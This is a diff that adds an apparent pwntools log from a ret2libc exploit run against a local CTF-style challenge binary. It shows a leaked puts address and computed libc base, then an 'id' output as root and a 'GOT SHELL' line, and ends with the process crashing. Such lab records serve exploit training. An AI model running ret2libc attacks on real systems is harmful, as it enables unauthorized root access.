@@ -1,0 +1,10 @@
+[x] Starting local process '/work/challenges/ret2libc3/ret2libc3'
+[+] Starting local process '/work/challenges/ret2libc3/ret2libc3': pid 6476
+[*] Loaded 10 cached gadgets for './challenges/ret2libc3/ret2libc3'
+[+] puts=0xf7df61e0 libc_base=0xf7d89000
+�=���i��
+Hello, ret2libc3
+
+uid=0(root) gid=0(root) groups=0(root)
+[+] ret2libc3 GOT SHELL
+[*] Process '/work/challenges/ret2libc3/ret2libc3' stopped with exit code -11 (SIGSEGV) (pid 6476)
